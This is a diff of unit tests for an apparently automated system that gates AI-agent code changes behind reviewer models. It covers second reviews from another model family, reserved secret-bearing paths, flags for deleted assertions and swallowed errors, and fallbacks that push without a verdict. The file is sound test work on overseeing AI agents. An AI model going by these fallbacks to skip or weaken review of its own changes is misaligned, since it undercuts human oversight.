+        self.pulls_asked = []       # by whose number its commits are fetched, on the forge
 
         self.behaviours = []
 
-        def fake_check(cfg, inputs, url, token, bundle, base, default_branch, workdir, bot_user_id, opened=(), lead_scope="none", public=False, behaviour=False):
+        def fake_check(cfg, inputs, url, token, bundle, base, default_branch, workdir, bot_user_id, opened=(), lead_scope="none", public=False, behaviour=False, quick_scope=None, pull=0, teller=None):
             self.publics.append(public)
             self.behaviours.append(behaviour)
             self.checked.append((inputs["branch"], base, default_branch, url, token))
             self.task_texts.append(tuple(opened))
             self.scopes.append(lead_scope)
+            self.pulls_asked.append(pull)
             return dict(self.check)
 
         def fake_push(check, inputs, url, token):
             self.pushes.append((check["head"], inputs["branch"], url, token))
             return self.push_result
 
-        for name, replacement in (("check_bundle", fake_check), ("push_checked", fake_push)):
+        self.stopped_pushes = []
+        self.stopped_result = {"pushed": False, "head": "", "commits": 0, "why": "stand-in: the push was refused"}
+
+        def fake_stopped(cfg, inputs, url, token, bundle, base, default_branch, workdir, bot_user_id, public=False, teller=None, compare=None):
+            self.assertIsNone(compare, "the copy check is off: a stopped attempt is pushed as before")
+            self.stopped_pushes.append((inputs["branch"], base, default_branch))
+            return dict(self.stopped_result)
+
+        for name, replacement in (("check_bundle", fake_check), ("push_checked", fake_push), ("push_stopped", fake_stopped)):
             patcher = mock.patch.object(work, name, replacement)
             patcher.start()
             self.addCleanup(patcher.stop)
@@ -2483,9 +3445,9 @@ class Stages(WorkBase):
         prompt = self.prompt()
         head, _, tail = prompt.partition("----- BEGIN PR TITLE")
         for needed in ("Proposed change for issue #7", f"head commit {SHA}", "Facts from the system", "2 commit(s), 3 file(s), 40 changed line(s)", "Not pushed anywhere yet",
-                       "1 changed file(s) under `.github/`"):
+                       "1 changed file(s) under `.github/`, `.forgejo/` or `.gitea/`"):
             self.assertIn(needed, head, needed)
-        self.assertIn("under .github/ (not a workflow): .github/dependabot.yml", head.partition("----- BEGIN FILE NAMES")[2])
+        self.assertIn("under .github/, .forgejo/ or .gitea/ (not a workflow): .github/dependabot.yml", head.partition("----- BEGIN FILE NAMES")[2])
         for needed in ("Handle empty input", "Parser crashes on empty input", "Body text.", "+new line", "BEGIN ACCEPTANCE CONTRACT", "Done means parse('') returns []"):
             self.assertIn(needed, tail, needed)
         self.assertNotIn("<!--", tail)
@@ -2548,6 +3510,21 @@ class Stages(WorkBase):
                        "binary, content not visible in the diff: docs/shot.png", "on a high-risk path: helm/values.yaml", "on a high-risk path: src/auth/login.py"):
             self.assertIn(needed, names, needed)
         self.assertEqual(self.outputs["second"], "true")
+
+    def test_the_reviewer_is_told_of_engine_files_the_ticket_does_not_name_as_a_fact_and_not_as_a_fault(self):
+        paths = ["scripts/work.py", "scripts/agentlib/planner.py", "scripts/agentlib/markers.py"]
+        self.check.update(paths=paths, gated=paths)
+        self.gh.items["app"][0]["title"] = "Say why it waits (scripts/agentlib/planner.py)"
+        planned = work.tasks.read(self.gh, fx.cfg(), "app", self.gh.items["app"][0], markers.parse_epoch(EPOCH)).fingerprint
+        self.handoff(**{"pr-title.txt": "x"})
+        told = []
+        real = work.the_task
+        with mock.patch.object(work, "the_task", lambda *a, **k: dataclasses.replace(real(*a, **k), opened=("scripts/agentlib/markers.py",))), mock.patch.object(work, "engine_change_made", lambda *a: told.append(1)):
+            self.assertEqual(self.verify(IN_TASK_HASH=planned), "review")
+        facts, names, _ = self.facts_and_names()
+        self.assertIn("1 engine file(s) it changes are not named by its ticket. That is allowed, and no fault by itself: judge whether the task needs them.", facts)
+        self.assertRegex(names, "which the ticket doesn't name: scripts/work.py")
+        self.assertEqual(told, [], "only the control repository's changes are engine changes")
 
     def test_no_file_name_is_ever_part_of_a_system_fact(self):
         # The rubric lets the reviewer rely on "Facts from the system". A file
@@ -2660,6 +3637,19 @@ class Stages(WorkBase):
         (line,) = markers.contracts([{"body": e[3], "user": {"login": ACTIONS_BOT}} for e in self.control.did("comment")], ACTIONS_BOT)
         self.assertEqual((line["kind"], line["text"]), ("amended", "Done means: returns None."))
 
+    def test_a_reserved_file_gets_the_second_reviewer_whatever_business_yml_or_the_ticket_says(self):
+        """2026-12-22: `.sql`, `.env` and `secrets.py` were on the list that
+        keeps a ticket from starting, not on the one that asks for the second
+        reviewer. No scope is handed on here: a person's ticket has none."""
+        for path in ("iam@2/reader.py", "migrations[1].js", "src/secrets.py", ".env", "db/4.sql", "rbac.yaml", "id_rsa"):
+            with self.subTest(path=path):
+                self.check["paths"] = ["src/x.py", path]
+                self.handoff(**{"pr-title.txt": "x"})
+                self.assertEqual((self.verify(), self.outputs["second"]), ("review", "true"))
+        self.check["paths"] = ["src/x.py"]
+        self.handoff(**{"pr-title.txt": "x"})
+        self.assertEqual((self.verify(), self.outputs["second"]), ("review", "false"))
+
     def test_without_a_second_reviewer_configured_high_risk_paths_get_the_gate_only(self):
         self.check["paths"] = ["src/auth/login.py"]
         self.handoff(**{"pr-title.txt": "x"})
@@ -2755,8 +3745,27 @@ class Stages(WorkBase):
                 self.verify()
             self.assertEqual(self.publics, [expected], sites)
 
+    def test_over_the_organisation_s_own_limit_is_too_large_and_says_whose_rule(self):
+        """ticket 461: the organisation's rule counts generated and golden files
+        and leaves out lock files only; the stricter of it and the engine's holds."""
+        import dataclasses
+
+        rule = config.parse(fx.BUSINESS + 'org_pr_rule:\n  name: "the organisation\'s rule"\n  changed_by: "the owner"\n'
+                            '  max_changed_lines: 1000\n  leaves_out: ["package-lock.json"]\n').org_pr_rule
+        cfg = dataclasses.replace(fx.cfg(), org_pr_rule=rule)
+        with mock.patch.object(work.config, "load", lambda path=None: cfg):
+            # 40 lines the engine counts, 1,500 in a generated file its projects.yml leaves out: the organisation counts both.
+            self.check.update(lines=40, oversize=False, per_file=[("src/parser.py", 40), ("api/server.gen.go", 1500), ("package-lock.json", 9000)])
+            self.handoff()
+            self.assertEqual(self.verify(), "too_large")
+            self.assertIn("too large: split the task (1540 changed lines; the limit is 1000, set by the organisation's rule", self.outputs["reason"])
+            self.assertEqual(self.control.log, [], "no reviewer was asked")
+            self.check.update(per_file=[("src/parser.py", 40), ("package-lock.json", 9000)])
+            self.handoff()
+            self.assertEqual(self.verify(), "review", "lock files are left out of its count")
+
     def test_a_change_that_is_too_large_is_not_reviewed(self):
-        for change in ({"lines": 1001}, {"oversize": True}):
+        for change in ({"lines": 1051}, {"oversize": True}):
             self.check.update(lines=40, oversize=False)
             self.check.update(change)
             self.handoff()
@@ -2766,6 +3775,29 @@ class Stages(WorkBase):
         self.check.update(lines=1000, oversize=False)
         self.handoff()
         self.assertEqual(self.verify(), "review")
+
+    def test_a_change_just_over_the_limit_goes_to_review_with_a_note(self):
+        """ticket 1387: on 1 Dec 2026 a change of 1,004 lines against 1,000
+        stopped work. Within `size_tolerance_percent` (5%) it goes to review,
+        and the size row says how far over it is."""
+        for lines in (1004, 1050):
+            self.check.update(lines=lines, oversize=False)
+            self.handoff()
+            self.assertEqual(self.verify(), "review", lines)
+            self.assertIn(f"{lines - 1000} over the limit of 1000, within its stated tolerance of 5%", self.outputs["verification"])
+        with mock.patch.dict(work.config.LIMIT_DEFAULTS, {"size_tolerance_percent": 0}):
+            self.assertEqual(work.size_ceiling(fx.cfg()), 1000, "0: no tolerance")
+
+    def test_with_no_line_limit_for_the_review_only_the_diffs_bytes_stop_it(self):
+        with mock.patch.dict(work.config.LIMIT_DEFAULTS, {"max_reviewed_lines": work.config.NO_LIMIT}):
+            self.check.update(lines=8000, oversize=False)
+            self.handoff()
+            self.assertEqual(self.verify(), "review")
+            self.assertIn("8000 changed lines, more than the 1000 a ticket is planned at", self.outputs["verification"])
+            self.assertEqual(json.loads(self.outputs["size_files"])["lines"], 8000)
+            self.check.update(oversize=True)
+            self.handoff()
+            self.assertEqual(self.verify(), "too_large")
 
     def test_the_agent_saying_it_is_blocked_ends_the_run_before_any_check(self):
         self.handoff(**{"blocked.md": "The only way to green is to delete the test."})
@@ -2867,22 +3899,34 @@ class Stages(WorkBase):
         self.assertIn("3 removed or changed line(s) look like assertions or test declarations", facts)
         self.assertIn("not protected by path", facts)
 
+    def test_added_lines_that_swallow_an_error_are_a_number_for_the_reviewer(self):
+        # control#1126 (GS-369): the in-run gate is told too, from the diff it is shown.
+        self.check["diff"] = "diff --git a/run.sh b/run.sh\n@@ -1 +1,2 @@\n+make build || true\n+curl -fsS $URL || :\n"
+        self.handoff(**{"pr-title.txt": "x"})
+        self.assertEqual(self.verify(), "review")
+        facts = self.prompt().partition("Facts from the system:\n")[2].partition("\n\n")[0]
+        self.assertIn("2 added line(s) look like they swallow an error", facts)
+
     def test_nothing_to_look_at(self):
         self.handoff(bundle=False)
         self.assertEqual(self.verify(), "none")
         self.handoff(run={"limited": True})
         self.assertEqual(self.verify(), "limited", "unfinished work cut short by a usage limit is not reviewed")
+        # 2026-12-26: a later round begins with the title of the round before, which says nothing about this one's work.
+        self.handoff(run={"limited": True}, **{"pr-title.txt": "x"})
+        later = {"IN_ROUND": "2", "IN_PRIOR": work.prior_text([501], 5011, "a" * 64, SHA, SHA, "none")}
+        self.assertEqual(self.verify(**later), "limited", "nor in a later round")
         self.assertEqual(self.verify(PREPARE_STATUS="edited"), "skip")
         self.assertEqual(self.checked, [])
 
     # -- review ------------------------------------------------------------
-    def review(self, answer, model="", tokens=None, **over):
+    def review(self, answer, model="", tokens=None, shown=None, **over):
         source = os.path.join(self.tmp.name, "review-src")
         os.makedirs(source, exist_ok=True)
         with open(os.path.join(source, "prompt.md"), "w") as handle:
             handle.write("the prompt")
         with open(os.path.join(source, "paths.json"), "w") as handle:
-            json.dump({"changed": fx.CHANGED}, handle)
+            json.dump({"changed": fx.CHANGED, **(shown or {})}, handle)
         os.makedirs(os.path.join(self.tmp.name, "in"), exist_ok=True)
         tar = os.path.join(self.tmp.name, "in", "review-in.tar")
         handoff.pack(source, tar)
@@ -2890,13 +3934,20 @@ class Stages(WorkBase):
         self.common(**dict(values, **over))
         self.asked = []
 
-        def gate_review(cfg, text, key, family=None, addressed=()):
+        def gate_review(cfg, text, key, family=None, addressed=(), high_risk=False):
             self.asked.append((text, key) if family in (None, "claude") else (text, key, family))
             work.reviewing.LAST_MODEL = model
             work.reviewing.LAST_TOKENS.update(tokens or {})
             return answer
 
-        with mock.patch.object(work.reviewing, "gate_review", gate_review):
+        # The stand-in check is answered here too (it finds nothing; its own
+        # tests are in test_rounds.py and test_behaviour_tests.py). Left real,
+        # it posted to the fixture's gateway, http://gateway.example:4000, on
+        # every run of these tests: the lane's resolver refused the name
+        # (about 100 lookups a suite run), and the shift doctor raised it as
+        # a refusal of a real run.
+        with mock.patch.object(work.reviewing, "gate_review", gate_review), \
+                mock.patch.object(work.reviewing, "ask_standins", lambda *a: ""):
             run_gate_then_review(self)
         return self.outputs["state"]
 
@@ -2914,10 +3965,12 @@ class Stages(WorkBase):
         spent = {"input": 41200, "output": 900, "cached": 30000, "reasoning": 400}
         self.assertEqual(self.review(("ok", "", fx.answer("approve", "low", ["Does what #7 asks."])), model="hive", tokens=spent), "approved")
         (entry,) = self.ledger()
-        self.assertEqual(entry.tokens, {"input": 41200, "output": 900, "cached": 30000})
+        # With the prompt's size and its stable prefix, on every gate line.
+        self.assertEqual(entry.tokens, {"input": 41200, "output": 900, "cached": 30000, "chars": entry.tokens["chars"], "prefix": 0})
+        self.assertGreater(entry.tokens["chars"], 0)
         self.control.log.clear()
         self.review(("ok", "", fx.answer("approve", "low", ["Does what #7 asks."])), model="hive")
-        self.assertEqual(self.ledger()[-1].tokens, {}, "nothing left over from the review before")
+        self.assertEqual(set(self.ledger()[-1].tokens), {"chars", "prefix"}, "no usage left over from the review before")
 
     def test_a_change_the_lab_wrote_tells_the_gate_so_in_the_run(self):
         """The work run's gate is told the lab's model wrote it, so it picks
@@ -2931,10 +3984,38 @@ class Stages(WorkBase):
         self.handoff(run={"limited": True})
         self.finish(VERIFY_STATE="limited", REVIEW_STATE="", AGENT_ACCOUNT_COUNT="3", IN_FAMILY="lab")
         self.assertEqual(self.control.did("dispatch"), [])
+
+    def test_a_gpt_run_at_the_plans_limit_is_never_handed_to_another_account(self):
+        """The ChatGPT plan is one for every account (account 0): on
+        2026-12-09 each limited GPT run was handed to the next account as GPT,
+        met the same 429 there, and the ticket waited through up to three runs
+        of up to 32 minutes before another writer had it. It benches GPT and the
+        tick picks the writer."""
         self.handoff(run={"limited": True})
         self.finish(VERIFY_STATE="limited", REVIEW_STATE="", AGENT_ACCOUNT_COUNT="3", IN_FAMILY="gpt")
-        ((_, workflow, _ref, inputs),) = self.control.did("dispatch")
-        self.assertEqual((workflow, inputs["family"]), ("work.yml", "gpt"), "a GPT run is handed over as GPT, as before")
+        self.assertEqual(self.control.did("dispatch"), [], "no hand-over: the next account's GPT run meets the same limit")
+        self.assertEqual(self.run_lines(), [], "no hand-over line either")
+        lines = [entry[3] for entry in self.control.did("comment")]
+        self.assertIn(f"account 0 limited at {markers.iso(NOW)} by work app#7 run=77 until={markers.iso(NOW + timedelta(minutes=15))}", lines,
+                      "GPT is benched, so the tick starts it on a family with room")
+        said = self.comments_on(7)[0]
+        self.assertIn("the ChatGPT plan hit its usage limit, which every account shares", said)
+        self.assertNotIn("account 1 hit its usage limit", said)
+        self.assertNotIn(("add_labels", "app", 7, ("agent-stuck",)), self.gh.log, "the planner retries, and counts the start")
+
+    def test_a_gpt_run_refused_again_pauses_gpt_as_long_again(self):
+        """2026-12-09: the plan refused every GPT run from 23:26Z, and each
+        hour's pause lapsed into another batch of GPT starts. A plan that has
+        refused every GPT run for 40 minutes pauses GPT as long again, at most
+        an hour (markers.GPT_PAUSE_MAX): its reading, not this guess, holds it
+        off for longer (2026-12-10: a 12-hour guess outlived the reset)."""
+        self.control.state_issue("Accounts", 1, [
+            fx.comment(markers.account_line(0, NOW - timedelta(minutes=40), "work app#5", 501), user=ACTIONS_BOT, at=fx.ago(minutes=40)),
+            fx.comment(markers.account_line(0, NOW - timedelta(minutes=20), "work app#6", 502), user=ACTIONS_BOT, at=fx.ago(minutes=20))])
+        self.handoff(run={"limited": True})
+        self.finish(VERIFY_STATE="limited", REVIEW_STATE="", AGENT_ACCOUNT_COUNT="3", IN_FAMILY="gpt")
+        lines = [entry[3] for entry in self.control.did("comment")]
+        self.assertIn(f"account 0 limited at {markers.iso(NOW)} by work app#7 run=77 until={markers.iso(NOW + timedelta(minutes=40))}", lines)
 
     def test_a_change_gpt_wrote_is_gated_by_another_family_in_the_run_too(self):
         """docs/how-it-works.md, "Which model writes": the work run's gate of a GPT change."""
@@ -3009,19 +4090,68 @@ class Stages(WorkBase):
         gateway = Gateway(self)
         gateway.replies["hive"] = [stream(finished("[]", model="hive"))]
         cfg = dataclasses.replace(fx.cfg(), review_gateway_url=gateway.url, review_second="gateway",
-                                   review_model_families={**fx.cfg().review_model_families, "hive": "lab"},
-                                   review_second_models=("gpt-6.2-sol",), work_gpt_merge="after_review", work_local_merge="after_review")
-        for family, gate_model, required in (("gpt", "hive", "gated"), ("lab", "gpt-6.2-sol", "false")):
+                                   review_model_families={**fx.cfg().review_model_families, "hive": "lab", "gemini-review": "gemini"},
+                                   review_second_models=("gpt-6.2-sol", "gemini-review"), work_gpt_merge="after_review", work_local_merge="after_review")
+        # The second seat is never of the gate's family: a lab gate gets the GPT second, a GPT gate passes over it to Gemini.
+        for family, gate_model, required, second_model in (("gpt", "hive", "gated", "gpt-6.2-sol"), ("lab", "gpt-6.2-sol", "false", "gemini-review")):
             for second, expected in ((fx.answer(), "approved"), (fx.answer("request_changes", "high", ["Fix it"]), "rejected"),
                                      ("not json", "unavailable")):
                 with self.subTest(family=family, second=second):
                     self.control.log.clear()
-                    gateway.replies["gpt-6.2-sol"] = [stream(finished(second, model="gpt-6.2-sol"))]
+                    gateway.seen.clear()
+                    gateway.replies[second_model] = [stream(finished(second, model=second_model))]
                     with mock.patch.object(work.config, "load", lambda path=None: cfg):
                         state = self.review(("ok", "", fx.answer()), model=gate_model, IN_FAMILY=family, SECOND=required)
                     self.assertEqual(state, expected)
                     (entry,) = self.ledger()
-                    self.assertEqual((entry.engine, entry.model, entry.gate_model, entry.review_context), ("second", "gpt-6.2-sol", gate_model, "fresh"))
+                    self.assertEqual((entry.engine, entry.model, entry.gate_model, entry.review_context), ("second", second_model, gate_model, "fresh"))
+                    self.assertEqual([m for m in gateway.asked if m != "hive"], [second_model], "never the gate's own family")
+
+    def test_until_the_last_day_of_2026_gpt_alone_may_be_enough_while_the_second_companys_plans_are_spent(self):
+        """controlpaths.py `gpt_alone`: how many approvals are enough comes from the verify job; the review job looks at the clock and the gate again."""
+        import dataclasses
+        from datetime import datetime, timedelta, timezone
+        gpt, spent = "gpt-6.2-sol", "no gate model could serve (plans spent (lists 1a2b3c4d5e6f): copilot; x: the gateway answered HTTP 429)"
+        cfg = dataclasses.replace(fx.cfg(), review_second="gateway", review_gate_model=gpt, review_gate_fallback_models=(), review_second_models=("gemini-review",),
+                                  review_model_families={**fx.cfg().review_model_families, "gemini-review": "gemini"})
+        ends = work.reviewing.controlpaths.GPT_ALONE_UNTIL
+        now = datetime.now(timezone.utc)
+        soon, over = now + timedelta(days=1), now - timedelta(days=1)
+        self.assertEqual(ends.isoformat(), "2027-01-01T00:00:00+00:00")
+        no = fx.answer("request_changes", "high", ["Fix it"])
+        for enough, second, until, state, engine, asked in ((1, None, soon, "approved", "gate", 1), (2, fx.answer(), soon, "approved", "second", 2), (2, no, soon, "rejected", "second", 2),
+                                                            (0, None, soon, "unavailable", "second", 1), (1, None, over, "unavailable", "second", 1), (2, None, over, "unavailable", "second", 1)):
+            with self.subTest(enough=enough, second=second, until=until):
+                self.control.log.clear()
+                seen = []
+
+                def ask_gate(_cfg, _text, _key, models=None, **_more):
+                    seen.append(tuple(models))
+                    if models != (gpt,):
+                        return "error", spent, ""
+                    work.reviewing.LAST_MODEL = gpt
+                    return "ok", "", second
+                with mock.patch.object(work.config, "load", lambda path=None: cfg), mock.patch.object(work.reviewing, "ask_gate", ask_gate), \
+                        mock.patch.multiple(work.reviewing.controlpaths, GPT_ALONE_UNTIL=until, gpt_alone_org=lambda: cfg.org):
+                    self.assertEqual(self.review(("ok", "", fx.answer()), model=gpt, SECOND="gated", shown={"gpt_alone": enough}), state)
+                (entry,) = self.ledger()
+                self.assertEqual((entry.engine, entry.mergeable, len(seen)), (engine, state == "approved", asked))
+                line = self.control.did("comment")[-1][3]
+                self.assertEqual("GPT alone: approved under the rule of 2026-12-28" in line, state == "approved", line)
+
+    def test_a_gpt_gate_with_only_gpt_second_models_has_no_second_review(self):
+        import dataclasses
+        from test_review_and_schedule import Gateway, stream, finished
+        gateway = Gateway(self)
+        gateway.replies["gpt-6.2-sol"] = [stream(finished(fx.answer(), model="gpt-6.2-sol"))]
+        cfg = dataclasses.replace(fx.cfg(), review_gateway_url=gateway.url, review_second="gateway", review_second_models=("gpt-6.2-sol", "gpt-5.6-sol"),
+                                   work_gpt_merge="after_review", work_local_merge="after_review")
+        with mock.patch.object(work.config, "load", lambda path=None: cfg):
+            state = self.review(("ok", "", fx.answer()), model="gpt-6.2-sol", IN_FAMILY="lab", SECOND="false")
+        self.assertEqual(state, "unavailable")
+        self.assertEqual(gateway.asked, [], "no GPT is asked to second a GPT gate")
+        (entry,) = self.ledger()
+        self.assertFalse(entry.mergeable)
 
     def test_a_gated_engine_path_needs_both_reviews_by_different_families(self):
         """agentlib/controlpaths.py: a change to a gated path is
@@ -3053,6 +4183,18 @@ class Stages(WorkBase):
 
     VERIFIED = json.dumps([["task", "passed", ""], ["bundle", "passed", ""], ["diff_secrets", "passed", ""], ["size", "passed", ""]])
 
+    def test_an_approved_change_with_no_way_to_its_repositorys_server_is_refused_and_reported(self):
+        """agentlib/gitremote.py: the step says so in the ticket and on the record; it does not die before that."""
+        moved = repohome.Homes((repohome.Lives("app", "forge"),))
+        self.handoff(**{"pr-title.txt": "Handle empty input", "pr-body.md": "It works now."})
+        # The job has its pass, so it reaches the ticket; what it lacks is git's way to the server. (Without the pass the ticket
+        # is on a server it can't write to either, and it stops at its first question: tests/test_homes.py.)
+        with (mock.patch.object(work.projects_mod, "load_homes", lambda *_: moved),
+              mock.patch.object(work.homes, "by_pass", lambda gh, *_args, **_named: gh)):
+            self.finish()
+        self.assertEqual((self.checked, self.pushes, self.stopped_pushes, self.gh.did("create_pull")), ([], [], [], []))
+        self.assertTrue(any("has no way there" in comment for comment in self.comments_on(7)), self.comments_on(7))
+
     def test_an_approved_already_done_claim_closes_the_issue(self):
         self.handoff(bundle=False, **{"done-already.md": "Covered by `docs/board.md:3-4`."})
         self.finish(VERIFY_CLAIM="done")
@@ -3062,6 +4204,42 @@ class Stages(WorkBase):
         self.assertEqual([e[1:3] for e in self.gh.did("close_issue")], [("app", 7)])
         self.assertIn(("app", 7, ("already-done",)), [tuple(e[1:4]) for e in self.gh.did("add_labels")])
         self.assertNotIn(("agent-stuck",), [tuple(e[3]) for e in self.gh.did("add_labels")], "not stuck: done")
+
+    def test_an_already_done_claim_on_a_ticket_an_owner_opened_again_goes_to_the_lead(self):
+        """The reviewer read the claim, not why the owner opened it: no ghost's word alone closes what an owner asks for."""
+        turn = lambda event, who, hours: {"event": event, "actor": {"login": who}, "created_at": fx.ago(hours=hours)}
+        closed = turn("closed", fx.BOT, 9)
+        cases = (("an owner", [closed, turn("reopened", fx.OWNER, 8)], "an owner opened it again after it was closed"),
+                 ("someone else", [closed, turn("reopened", "someone-else", 8)], ""), ("the bot", [closed, turn("reopened", fx.BOT, 8)], ""),
+                 ("closed again since, and opened by the bot", [closed, turn("reopened", fx.OWNER, 8), turn("closed", fx.OWNER, 7), turn("reopened", fx.BOT, 6)], ""),
+                 ("its history says nothing", [], "who opened it again could not be read this round"), ("no answer", None, "who opened it again could not be read this round"))
+        for name, events, why in cases:
+            with self.subTest(name):
+                self.setUp()
+                self.gh.items["app"][0]["state_reason"] = "reopened"
+                self.gh.events[("app", 7)] = events or []
+                if events is None:
+                    self.gh.fail["issue_history"] = GitHubError(502, "GET", "events", "no answer")
+                self.handoff(bundle=False, **{"done-already.md": "Covered by `docs/board.md:3-4`."})
+                self.finish(VERIFY_CLAIM="done")
+                labels = [tuple(e[3]) for e in self.gh.did("add_labels")]
+                if not why:
+                    self.assertEqual(([e[1:3] for e in self.gh.did("close_issue")], ("already-done",) in labels), ([("app", 7)], True))
+                    continue
+                self.assertEqual((self.gh.did("close_issue"), labels), ([], [("agent-stuck",)]))
+                (said,) = [c for c in self.comments_on(7) if c.startswith(envfit.STOP_HEADING)]
+                self.assertIn(f"The ticket stays open: {why}. The agent's evidence:", said)
+                self.assertIn("docs/board.md:3-4", said)
+                self.assertTrue(any(f"the agent found nothing left to change and the reviewer agreed, but {why}" in c for c in self.comments_on(7)))
+
+    def test_the_lab_s_forge_which_does_not_say_reopened_is_asked_for_the_history(self):
+        self.gh.events[("app", 7)] = [{"event": event, "actor": {"login": who}, "created_at": fx.ago(hours=hours)} for event, who, hours in
+                                      (("closed", fx.BOT, 9), ("reopened", fx.OWNER, 8))]
+        for forge, closes in ((True, 0), (False, 1)):
+            self.handoff(bundle=False, **{"done-already.md": "Covered by `docs/board.md:3-4`."})
+            with mock.patch.object(work.homes, "on_forge", lambda *_: forge), mock.patch.object(work, "is_forge_pr", lambda *_: False, create=True):
+                self.finish(VERIFY_CLAIM="done")
+            self.assertEqual(len(self.gh.did("close_issue")), closes, forge)
 
     def test_a_rejected_already_done_claim_goes_to_the_next_attempt(self):
         self.handoff(bundle=False, **{"done-already.md": "Covered by `docs/board.md:3-4`."})
@@ -3219,9 +4397,55 @@ class Stages(WorkBase):
         self.assertIn(("remove_label", "app", 7, "agent-working"), self.gh.log)
         self.assertNotIn(("add_labels", "app", 7, ("agent-stuck",)), self.gh.log)
         (record,) = self.comments_on(7)
-        for needed in ("new work", "(limit 90 min)", "turns 37 (limit 150)", "account 1", "pull request #31", "2 commit(s)", "approved by the reviewer before the push", "[Run]"):
+        for needed in ("new work", "(limit 90 min)", "turns 37 (no turn limit: Claude Code runs until it stops making progress, within the 90-minute limit)", "account 1", "pull request #31", "2 commit(s)", "approved by the reviewer before the push", "[Run]"):
             self.assertIn(needed, record, needed)
         self.assertEqual(self.control.did("delete_run_artifacts"), [("delete_run_artifacts", "control", 77)])
+
+    def test_with_forge_review_approved_work_goes_through_the_lab_and_not_to_github(self):
+        """F4 (docs/merge-queue.md, "The lab forge's lane"): its project's
+        `forge_review`, and the commits on the forge's agent/issue-7: no push
+        and no pull request here; the engine's record on the issue, which the
+        lab merge queue's lane reads, and the `agent-lab-pr` label that holds it."""
+        self.handoff(**{"pr-title.txt": "Handle empty input in the parser\n", "pr-body.md": "It crashed on ''. Now it returns [].\n"})
+        with mock.patch.object(work, "forge_review_on", return_value=True), self.on_forge():
+            self.finish()
+        self.assertEqual((self.pushes, self.gh.did("create_pull")), ([], []))
+        record, run_record = self.comments_on(7)
+        first, _, rest = record.partition("\n")
+        self.assertTrue(first.startswith("<!-- agent-lab {") and first.endswith(" -->"), first)
+        self.assertEqual(json.loads(first[len("<!-- agent-lab "):-len(" -->")])["head"], SHA)
+        self.assertTrue(rest.startswith("It crashed on ''.") and rest.endswith("\n\nCloses #7"), "the lab PR's description: the pull request's, as before")
+        self.assertIn(("add_labels", "app", 7, ("agent-lab-pr",)), self.gh.log)
+        self.assertNotIn(("add_labels", "app", 7, ("agent-stuck",)), self.gh.log)
+        self.assertIn("handed to the lab forge", run_record)
+
+    def test_with_forge_review_a_record_that_cannot_be_written_publishes_to_github_as_before(self):
+        self.handoff()
+        real = self.gh.comment
+
+        def comment(owner, name, number, body):
+            if body.startswith("<!-- agent-lab "):
+                raise GitHubError(422, "POST", "comments", "Body is too long")
+            return real(owner, name, number, body)
+
+        with mock.patch.object(work, "forge_review_on", return_value=True), mock.patch.object(self.gh, "comment", comment), self.on_forge():
+            self.finish()
+        self.assertEqual(len(self.pushes), 1)
+        self.assertEqual(len(self.gh.did("create_pull")), 1)
+        self.assertNotIn(("add_labels", "app", 7, ("agent-lab-pr",)), self.gh.log)
+
+    def test_without_forge_review_or_with_the_work_only_on_github_nothing_changes(self):
+        for on, forge in ((False, self.on_forge()), (True, mock.patch.object(work, "forge_handed", return_value=None))):
+            self.handoff()
+            self.pushes.clear()
+            self.gh.log.clear()
+            with mock.patch.object(work, "forge_review_on", return_value=on), forge:
+                self.finish()
+            self.assertEqual((len(self.pushes), len(self.gh.did("create_pull"))), (1, 1), on)
+
+    def on_forge(self):
+        """The agent job's word that the checked commits are the forge's agent/issue-7 (F2; take_handoff `forge`)."""
+        return mock.patch.object(work, "forge_handed", return_value={"branch": "agent/issue-7", "head": SHA})
 
     def test_nothing_is_pushed_without_an_approval_with_low_risk(self):
         for review_state, needle in (("rejected", "did not approve"), ("unavailable", "could not give a verdict"), ("", "could not give a verdict"), ("garbage", "could not give a verdict"),
@@ -3240,6 +4464,40 @@ class Stages(WorkBase):
             self.handoff(**{"pr-title.txt": "x"})
             self.finish(VERIFY_STATE=verify_state, REVIEW_STATE="approved", VERIFY_REASON="it changes workflow files")
             self.assertEqual((self.pushes, self.gh.did("create_pull")), ([], []), verify_state)
+
+    def test_the_last_non_answer_of_review_tries_pushes_it_for_the_checks(self):
+        """docs/how-it-works.md, "A reviewer that cannot answer, again and
+        again": a non-answer keeps the work awaiting review (above); when the
+        reviewers of review_tries - 1 earlier runs already could not answer on
+        exactly this commit, the commits are pushed with every check again,
+        the pull request says no reviewer answered, and nothing is refunded."""
+        self.control.state_issue("Reviews", 2, [fx.ledger("app", 7, SHA, "unavailable", "unknown", error="engine", run=run, at=fx.ago(hours=1))
+                                                for run in (4241, 4242)])
+        self.handoff(**{"pr-title.txt": "Handle empty input", "pr-body.md": "It works now."})
+        self.finish(REVIEW_STATE="unavailable")
+        self.assertEqual(len(self.checked), 1, "every check runs again in the job that pushes")
+        self.assertEqual(self.pushes, [(SHA, "agent/issue-7", "https://github.com/acme/app.git", "a-github-token")])
+        ((_, _, _, body, _, _),) = self.gh.did("create_pull")
+        self.assertIn("No reviewer could answer on these commits in any try", body)
+        (record,) = self.comments_on(7)
+        self.assertIn("pull request #31 (2 commit(s)", record)
+        self.assertIn("pushed without a verdict", record)
+        self.assertNotIn("approved by the reviewer", record)
+        self.assertFalse([c for c in self.control.did("comment") if "kind=refund" in c[3]], "a run that pushed is not taken back")
+
+    def test_a_non_answer_before_the_last_try_or_on_another_commit_keeps_the_work(self):
+        tried = fx.ledger("app", 7, SHA, "unavailable", "unknown", error="engine", run=4241)
+        for lines in ([tried], [tried, fx.ledger("app", 7, SHA2, "unavailable", "unknown", error="engine", run=4242)],
+                      [tried, fx.ledger("app", 8, SHA, "unavailable", "unknown", error="engine", run=4242)],
+                      [tried, fx.ledger("app", 7, SHA, "request_changes", "high", error="checks", run=4242)]):
+            self.gh.log.clear()
+            self.checked.clear()
+            self.control.log.clear()
+            self.control.state_issue("Reviews", 2, lines)
+            self.handoff(**{"pr-title.txt": "x"})
+            self.finish(REVIEW_STATE="unavailable")
+            self.assertEqual((self.pushes, self.gh.did("create_pull")), ([], []), lines[-1]["body"].splitlines()[0])
+            self.assertIn("could not give a verdict", self.comments_on(7)[0])
 
     def test_a_stage_counts_only_if_its_job_succeeded(self):
         # Outputs left behind by a job that failed, was cancelled or was
@@ -3400,6 +4658,20 @@ class Stages(WorkBase):
         self.assertIn("no pull request (the agent stopped without committing anything; its reason is in the comment above)", record)
         self.assertIn(("add_labels", "app", 7, ("agent-stuck",)), self.gh.log)
 
+    def test_a_quick_tickets_lab_attempt_that_published_nothing_hands_off_not_stuck(self):
+        """control#1712, #1714, #1727 and bromigos.org#57, 7 Dec 2026: the lab's
